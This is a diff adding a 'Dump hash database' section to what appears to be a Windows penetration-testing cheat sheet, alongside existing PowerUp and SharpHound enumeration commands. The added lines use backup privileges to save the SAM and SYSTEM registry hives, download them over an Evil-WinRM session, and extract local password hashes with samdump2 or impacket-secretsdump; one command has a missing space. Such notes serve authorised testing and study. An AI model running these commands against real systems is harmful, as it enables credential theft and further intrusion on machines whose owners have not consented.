@@ -56,3 +56,20 @@ Import-Module .\PowerUp.ps1; Invoke-AllChecks
 # SharpHound (BloodHound collector)
 .\SharpHound.exe -c All
 ```
+
+##### Dump hash database
+Prerequisite : 
+- SeBackupPrivilege
+- SeRestorePrivilege
+
+```
+# Within Evil-WinRM
+reg save hklm\system .\system
+reg save hklm\sam.\sam
+download sam
+download system
+
+# Outside Evil-WinRM, use one of the commands below
+samdump2 system sam
+impacket-secretsdump -sam sam -system system LOCAL
+```
